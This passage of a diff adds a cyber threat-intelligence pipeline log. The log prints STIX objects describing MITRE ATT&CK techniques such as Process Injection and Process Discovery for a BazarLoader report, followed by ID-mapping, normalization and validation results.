encrypting C2 communications in support of an orchestrator module. For example, an embedded module may be injected into default browsers, allowing adversaries to then communicate via the network.(Citation: Malware Analysis Report ComRAT)",
+      "kill_chain_phases": [
+        {
+          "kill_chain_name": "mitre-attack",
+          "phase_name": "defense-evasion"
+        }
+      ],
+      "x_mitre_attack_spec_version": "3.2.0",
+      "x_mitre_contributors": [
+        "Nick Cairns, @grotezinfosec"
+      ],
+      "x_mitre_deprecated": false,
+      "x_mitre_detection": "",
+      "x_mitre_domains": [
+        "enterprise-attack"
+      ],
+      "x_mitre_is_subtechnique": true,
+      "x_mitre_modified_by_ref": "identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5",
+      "x_mitre_platforms": [
+        "Linux",
+        "macOS",
+        "Windows"
+      ],
+      "x_mitre_version": "1.2"
+    },
+    {
+      "type": "attack-pattern",
+      "spec_version": "2.1",
+      "id": "attack-pattern--43e7dc91-05b2-474c-b9ac-2ed4fe101f4d",
+      "created": "2017-05-31T21:30:47.843Z",
+      "created_by_ref": "identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5",
+      "revoked": false,
+      "external_references": [
+        {
+          "source_name": "mitre-attack",
+          "url": "https://attack.mitre.org/techniques/T1055",
+          "external_id": "T1055"
+        },
+        {
+          "source_name": "GNU Acct",
+          "description": "GNU. (2010, February 5). The GNU Accounting Utilities. Retrieved December 20, 2017.",
+          "url": "https://www.gnu.org/software/acct/"
+        },
+        {
+          "source_name": "Elastic Process Injection July 2017",
+          "description": "Hosseini, A. (2017, July 18). Ten Process Injection Techniques: A Technical Survey Of Common And Trending Process Injection Techniques. Retrieved December 7, 2017.",
+          "url": "https://www.endgame.com/blog/technical-blog/ten-process-injection-techniques-technical-survey-common-and-trending-process"
+        },
+        {
+          "source_name": "RHEL auditd",
+          "description": "Jahoda, M. et al.. (2017, March 14). redhat Security Guide - Chapter 7 - System Auditing. Retrieved December 20, 2017.",
+          "url": "https://access.redhat.com/documentation/en-us/red_hat_enterprise_linux/6/html/security_guide/chap-system_auditing"
+        },
+        {
+          "source_name": "ArtOfMemoryForensics",
+          "description": "Ligh, M.H. et al.. (2014, July). The Art of Memory Forensics: Detecting Malware and Threats in Windows, Linux, and Mac Memory. Retrieved December 20, 2017."
+        },
+        {
+          "source_name": "Microsoft Sysmon v6 May 2017",
+          "description": "Russinovich, M. & Garnier, T. (2017, May 22). Sysmon v6.20. Retrieved December 13, 2017.",
+          "url": "https://docs.microsoft.com/sysinternals/downloads/sysmon"
+        },
+        {
+          "source_name": "Chokepoint preload rootkits",
+          "description": "stderr. (2014, February 14). Detecting Userland Preload Rootkits. Retrieved December 20, 2017.",
+          "url": "http://www.chokepoint.net/2014/02/detecting-userland-preload-rootkits.html"
+        }
+      ],
+      "object_marking_refs": [
+        "marking-definition--fa42a846-8d90-4e51-bc29-71d5b4802168"
+      ],
+      "modified": "2025-10-24T17:48:43.053Z",
+      "name": "Process Injection",
+      "description": "Adversaries may inject code into processes in order to evade process-based defenses as well as possibly elevate privileges. Process injection is a method of executing arbitrary code in the address space of a separate live process. Running code in the context of another process may allow access to the process's memory, system/network resources, and possibly elevated privileges. Execution via process injection may also evade detection from security products since the execution is masked under a legitimate process. \n\nThere are many different ways to inject code into a process, many of which abuse legitimate functionalities. These implementations exist for every major OS but are typically platform specific. \n\nMore sophisticated samples may perform multiple process injections to segment modules and further evade detection, utilizing named pipes or other inter-process communication (IPC) mechanisms as a communication channel. ",
+      "kill_chain_phases": [
+        {
+          "kill_chain_name": "mitre-attack",
+          "phase_name": "defense-evasion"
+        },
+        {
+          "kill_chain_name": "mitre-attack",
+          "phase_name": "privilege-escalation"
+        }
+      ],
+      "x_mitre_attack_spec_version": "3.2.0",
+      "x_mitre_contributors": [
+        "Anastasios Pingios",
+        "Christiaan Beek, @ChristiaanBeek",
+        "Ryan Becwar"
+      ],
+      "x_mitre_deprecated": false,
+      "x_mitre_detection": "",
+      "x_mitre_domains": [
+        "enterprise-attack"
+      ],
+      "x_mitre_is_subtechnique": false,
+      "x_mitre_modified_by_ref": "identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5",
+      "x_mitre_platforms": [
+        "Linux",
+        "macOS",
+        "Windows"
+      ],
+      "x_mitre_version": "1.4"
+    },
+    {
+      "type": "attack-pattern",
+      "spec_version": "2.1",
+      "id": "attack-pattern--8f4a33ec-8b1f-4b80-a2f6-642b2e479580",
+      "created": "2017-05-31T21:30:48.728Z",
+      "created_by_ref": "identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5",
+      "revoked": false,
+      "external_references": [
+        {
+          "source_name": "mitre-attack",
+          "url": "https://attack.mitre.org/techniques/T1057",
+          "external_id": "T1057"
+        },
+        {
+          "source_name": "show_processes_cisco_cmd",
+          "description": "Cisco. (2022, August 16). show processes - . Retrieved July 13, 2022.",
+          "url": "https://www.cisco.com/c/en/us/td/docs/ios-xml/ios/fundamentals/command/cf_command_ref/show_monitor_permit_list_through_show_process_memory.html#wp3599497760"
+        },
+        {
+          "source_name": "Crowdstrike Hypervisor Jackpotting Pt 2 2021",
+          "description": "Michael Dawson. (2021, August 30). Hypervisor Jackpotting, Part 2: eCrime Actors Increase Targeting of ESXi Servers with Ransomware. Retrieved March 26, 2025.",
+          "url": "https://www.crowdstrike.com/en-us/blog/hypervisor-jackpotting-ecrime-actors-increase-targeting-of-esxi-servers/"
+        },
+        {
+          "source_name": "US-CERT-TA18-106A",
+          "description": "US-CERT. (2018, April 20). Alert (TA18-106A) Russian State-Sponsored Cyber Actors Targeting Network Infrastructure Devices. Retrieved October 19, 2020.",
+          "url": "https://www.us-cert.gov/ncas/alerts/TA18-106A"
+        },
+        {
+          "source_name": "Sygnia ESXi Ransomware 2025",
+          "description": "Zhongyuan Hau (Aaron), Ren Jie Yow, and Yoav Mazor. (2025, January 21). ESXi Ransomware Attacks: Stealthy Persistence through. Retrieved March 27, 2025.",
+          "url": "https://www.sygnia.co/blog/esxi-ransomware-ssh-tunneling-defense-strategies/"
+        }
+      ],
+      "object_marking_refs": [
+        "marking-definition--fa42a846-8d90-4e51-bc29-71d5b4802168"
+      ],
+      "modified": "2025-10-24T17:49:05.839Z",
+      "name": "Process Discovery",
+      "description": "Adversaries may attempt to get information about running processes on a system. Information obtained could be used to gain an understanding of common software/applications running on systems within the network. Administrator or otherwise elevated access may provide better process details. Adversaries may use the information from [Process Discovery](https://attack.mitre.org/techniques/T1057) during automated discovery to shape follow-on behaviors, including whether or not the adversary fully infects the target and/or attempts specific actions.\n\nIn Windows environments, adversaries could obtain details on running processes using the [Tasklist](https://attack.mitre.org/software/S0057) utility via [cmd](https://attack.mitre.org/software/S0106) or <code>Get-Process</code> via [PowerShell](https://attack.mitre.org/techniques/T1059/001). Information about processes can also be extracted from the output of [Native API](https://attack.mitre.org/techniques/T1106) calls such as <code>CreateToolhelp32Snapshot</code>. In Mac and Linux, this is accomplished with the <code>ps</code> command. Adversaries may also opt to enumerate processes via `/proc`. ESXi also supports use of the `ps` command, as well as `esxcli system process list`.(Citation: Sygnia ESXi Ransomware 2025)(Citation: Crowdstrike Hypervisor Jackpotting Pt 2 2021)\n\nOn network devices, [Network Device CLI](https://attack.mitre.org/techniques/T1059/008) commands such as `show processes` can be used to display current running processes.(Citation: US-CERT-TA18-106A)(Citation: show_processes_cisco_cmd)",
+      "kill_chain_phases": [
+        {
+          "kill_chain_name": "mitre-attack",
+          "phase_name": "discovery"
+        }
+      ],
+      "x_mitre_attack_spec_version": "3.2.0",
+      "x_mitre_contributors": [
+        "Austin Clark, @c2defense"
+      ],
+      "x_mitre_deprecated": false,
+      "x_mitre_detection": "",
+      "x_mitre_domains": [
+        "enterprise-attack"
+      ],
+      "x_mitre_is_subtechnique": false,
+      "x_mitre_modified_by_ref": "identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5",
+      "x_mitre_platforms": [
+        "ESXi",
+        "Linux",
+        "macOS",
+        "Network Devices",
+        "Windows"
+      ],
+      "x_mitre_version": "1.6"
+    },
+    {
+      "type": "attack-pattern",
+      "spec_version": "2.1",
+      "id": "attack-pattern--70d81154-b187-45f9-8ec5-295d01255979",
+      "created": "2020-03-13T11:12:18.558Z",
+      "created_by_ref": "identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5",
+      "revoked": false,
+      "external_references": [
+        {
+          "source_name": "mitre-attack",
+          "url": "https://attack.mitre.org/techniques/T1574/005",
+          "external_id": "T1574.005"
+        },
+        {
+          "source_name": "mozilla_sec_adv_2012",
+          "description": "Robert Kugler. (2012, November 20). Mozilla Foundation Security Advisory 2012-98. Retrieved March 10, 2017.",
+          "url": "https://www.mozilla.org/en-US/security/advisories/mfsa2012-98/"
+        },
+        {
+          "source_name": "Executable Installers are Vulnerable",
+          "description": "Stefan Kanthak. (2015, December 8). Executable installers are vulnerable^WEVIL (case 7): 7z*.exe allows remote code execution with escalation of privilege. Retrieved December 4, 2014.",
+          "url": "https://seclists.org/fulldisclosure/2015/Dec/34"
+        }
+      ],
+      "object_marking_refs": [
+        "marking-definition--fa42a846-8d90-4e51-bc29-71d5b4802168"
+      ],
+      "modified": "2025-10-24T17:48:56.875Z",
+      "name": "Executable Installer File Permissions Weakness",
+      "description": "Adversaries may execute their own malicious payloads by hijacking the binaries used by an installer. These processes may automatically execute specific binaries as part of their functionality or to perform other actions. If the permissions on the file system directory containing a target binary, or permissions on the binary itself, are improperly set, then the target binary may be overwritten with another binary using user-level permissions and executed by the original process. If the original process and thread are running under a higher permissions level, then the replaced binary will also execute under higher-level permissions, which could include SYSTEM.\n\nAnother variation of this technique can be performed by taking advantage of a weakness that is common in executable, self-extracting installers. During the installation process, it is common for installers to use a subdirectory within the <code>%TEMP%</code> directory to unpack binaries such as DLLs, EXEs, or other payloads. When installers create subdirectories and files they often do not set appropriate permissions to restrict write access, which allows for execution of untrusted code placed in the subdirectories or overwriting of binaries used in the installation process. This behavior is related to and may take advantage of [DLL](https://attack.mitre.org/techniques/T1574/001) search order hijacking.\n\nAdversaries may use this technique to replace legitimate binaries with malicious ones as a means of executing code at a higher permissions level. Some installers may also require elevated privileges that will result in privilege escalation when executing adversary controlled code. This behavior is related to [Bypass User Account Control](https://attack.mitre.org/techniques/T1548/002). Several examples of this weakness in existing common installers have been reported to software vendors.(Citation: mozilla_sec_adv_2012)  (Citation: Executable Installers are Vulnerable) If the executing process is set to run at a specific time or during a certain event (e.g., system bootup) then this technique can also be used for persistence.",
+      "kill_chain_phases": [
+        {
+          "kill_chain_name": "mitre-attack",
+          "phase_name": "persistence"
+        },
+        {
+          "kill_chain_name": "mitre-attack",
+          "phase_name": "privilege-escalation"
+        },
+        {
+          "kill_chain_name": "mitre-attack",
+          "phase_name": "defense-evasion"
+        }
+      ],
+      "x_mitre_attack_spec_version": "3.2.0",
+      "x_mitre_contributors": [
+        "Travis Smith, Tripwire",
+        "Stefan Kanthak"
+      ],
+      "x_mitre_deprecated": false,
+      "x_mitre_detection": "",
+      "x_mitre_domains": [
+        "enterprise-attack"
+      ],
+      "x_mitre_is_subtechnique": true,
+      "x_mitre_modified_by_ref": "identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5",
+      "x_mitre_platforms": [
+        "Windows"
+      ],
+      "x_mitre_version": "1.1"
+    },
+    {
+      "modified": "2025-03-19T15:00:40.855Z",
+      "name": "The MITRE Corporation",
+      "description": "",
+      "identity_class": "organization",
+      "type": "identity",
+      "spec_version": "2.1",
+      "id": "identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5",
+      "created": "2017-06-01T00:00:00.000Z",
+      "object_marking_refs": [
+        "marking-definition--fa42a846-8d90-4e51-bc29-71d5b4802168"
+      ],
+      "x_mitre_attack_spec_version": "3.2.0"
+    },
+    {
+      "definition": {
+        "statement": "Copyright 2015-2025, The MITRE Corporation. MITRE ATT&CK and ATT&CK are registered trademarks of The MITRE Corporation."
+      },
+      "id": "marking-definition--fa42a846-8d90-4e51-bc29-71d5b4802168",
+      "type": "marking-definition",
+      "spec_version": "2.1",
+      "created": "2017-06-01T00:00:00.000Z",
+      "created_by_ref": "identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5",
+      "definition_type": "statement"
+    }
+  ]
+}
+
+[5] Assigning deterministic UUIDv5 IDs and rewriting references...
+========== ID MAPPING ==========
+report--tmp-1 -> report--6fcef299-9c5c-5a68-a3cc-5786e78fe6ae [replaced]
+malware--tmp-1 -> malware--feac1466-30a8-5b15-96b0-7b9df86d5289 [replaced]
+attack-pattern--c31aebd6-c9b5-420f-ba2a-5853bbf897fa -> attack-pattern--c31aebd6-c9b5-420f-ba2a-5853bbf897fa [preserved]
+attack-pattern--da051493-ae9c-4b1b-9760-c009c46c9b56 -> attack-pattern--da051493-ae9c-4b1b-9760-c009c46c9b56 [preserved]
+attack-pattern--045d0922-2310-4e60-b5e4-3302302cb3c5 -> attack-pattern--045d0922-2310-4e60-b5e4-3302302cb3c5 [preserved]
+attack-pattern--0f4a0c76-ab2d-4cb0-85d3-3f0efb8cba0d -> attack-pattern--0f4a0c76-ab2d-4cb0-85d3-3f0efb8cba0d [preserved]
+attack-pattern--322bad5a-1c49-4d23-ab79-76d641794afa -> attack-pattern--322bad5a-1c49-4d23-ab79-76d641794afa [preserved]
+attack-pattern--2e34237d-8574-43f6-aace-ae2915de8597 -> attack-pattern--2e34237d-8574-43f6-aace-ae2915de8597 [preserved]
+attack-pattern--a62a8db3-f23a-4d8f-afd6-9dbc77e7813b -> attack-pattern--a62a8db3-f23a-4d8f-afd6-9dbc77e7813b [preserved]
+attack-pattern--0533ab23-3f7d-463f-9bd8-634d27e4dee1 -> attack-pattern--0533ab23-3f7d-463f-9bd8-634d27e4dee1 [preserved]
+attack-pattern--43e7dc91-05b2-474c-b9ac-2ed4fe101f4d -> attack-pattern--43e7dc91-05b2-474c-b9ac-2ed4fe101f4d [preserved]
+attack-pattern--8f4a33ec-8b1f-4b80-a2f6-642b2e479580 -> attack-pattern--8f4a33ec-8b1f-4b80-a2f6-642b2e479580 [preserved]
+attack-pattern--70d81154-b187-45f9-8ec5-295d01255979 -> attack-pattern--70d81154-b187-45f9-8ec5-295d01255979 [preserved]
+identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5 -> identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5 [preserved]
+marking-definition--fa42a846-8d90-4e51-bc29-71d5b4802168 -> marking-definition--fa42a846-8d90-4e51-bc29-71d5b4802168 [preserved]
+
+[6] Running deterministic normalization/post-processing...
+Normalization changes:
+  [FIX] attack-pattern--c31aebd6-c9b5-420f-ba2a-5853bbf897fa: normalized/filled created.
+  [FIX] attack-pattern--c31aebd6-c9b5-420f-ba2a-5853bbf897fa: normalized/filled modified.
+  [FIX] attack-pattern--da051493-ae9c-4b1b-9760-c009c46c9b56: normalized/filled created.
+  [FIX] attack-pattern--da051493-ae9c-4b1b-9760-c009c46c9b56: normalized/filled modified.
+  [FIX] attack-pattern--045d0922-2310-4e60-b5e4-3302302cb3c5: normalized/filled created.
+  [FIX] attack-pattern--045d0922-2310-4e60-b5e4-3302302cb3c5: normalized/filled modified.
+  [FIX] attack-pattern--0f4a0c76-ab2d-4cb0-85d3-3f0efb8cba0d: normalized/filled created.
+  [FIX] attack-pattern--0f4a0c76-ab2d-4cb0-85d3-3f0efb8cba0d: normalized/filled modified.
+  [FIX] attack-pattern--322bad5a-1c49-4d23-ab79-76d641794afa: normalized/filled created.
+  [FIX] attack-pattern--322bad5a-1c49-4d23-ab79-76d641794afa: normalized/filled modified.
+  [FIX] attack-pattern--2e34237d-8574-43f6-aace-ae2915de8597: normalized/filled created.
+  [FIX] attack-pattern--2e34237d-8574-43f6-aace-ae2915de8597: normalized/filled modified.
+  [FIX] attack-pattern--a62a8db3-f23a-4d8f-afd6-9dbc77e7813b: normalized/filled created.
+  [FIX] attack-pattern--a62a8db3-f23a-4d8f-afd6-9dbc77e7813b: normalized/filled modified.
+  [FIX] attack-pattern--0533ab23-3f7d-463f-9bd8-634d27e4dee1: normalized/filled created.
+  [FIX] attack-pattern--0533ab23-3f7d-463f-9bd8-634d27e4dee1: normalized/filled modified.
+  [FIX] attack-pattern--43e7dc91-05b2-474c-b9ac-2ed4fe101f4d: normalized/filled created.
+  [FIX] attack-pattern--43e7dc91-05b2-474c-b9ac-2ed4fe101f4d: normalized/filled modified.
+  [FIX] attack-pattern--8f4a33ec-8b1f-4b80-a2f6-642b2e479580: normalized/filled created.
+  [FIX] attack-pattern--8f4a33ec-8b1f-4b80-a2f6-642b2e479580: normalized/filled modified.
+  [FIX] attack-pattern--70d81154-b187-45f9-8ec5-295d01255979: normalized/filled created.
+  [FIX] attack-pattern--70d81154-b187-45f9-8ec5-295d01255979: normalized/filled modified.
+  [FIX] identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5: normalized/filled created.
+  [FIX] identity--c78cb6e5-0c4b-4611-8297-d1b8b55e40b5: normalized/filled modified.
+  [FIX] marking-definition--fa42a846-8d90-4e51-bc29-71d5b4802168: normalized/filled created.
+  [FIX] report--6fcef299-9c5c-5a68-a3cc-5786e78fe6ae: rebuilt object_refs with 13 non-report object IDs.
+
+[7] Running layered STIX validation...
+
+========== INITIAL VALIDATION ==========
+Overall       : VALID
+Golden Schema : PASS
+ID / Refs     : PASS
+Project Rules : PASS
+stix2 Library : PASS (allow_custom=True)
+Patterns      : PASS
+
+[8] Validation passed directly; finalizing STIX...
+[OK] VALID_DIRECT: H:\CTI-Phase2-v2\output_sample\BazarLoader Adds Compromised Installers, ISO to Arrival and Delivery Vectors_stix.json
+
+============================================================================
+PIPELINE SUMMARY
+============================================================================
+TOTAL REPORTS                 : 1
+VALID DIRECT                  : 1
+VALID REPAIRED                : 0
+  ├─ deterministic            : 0
+  └─ with LLM                 : 0
+INVALID FINAL                 : 0
+PIPELINE FAILED               : 0
+SUCCESSFUL OUTPUTS            : 1
+OVERALL SUCCESS RATE          : 100.00%
+VALIDATION SUCCESS RATE       : 100.00%
+[OK] Summary saved: H:\CTI-Phase2-v2\output_sample\pipeline_summary.json
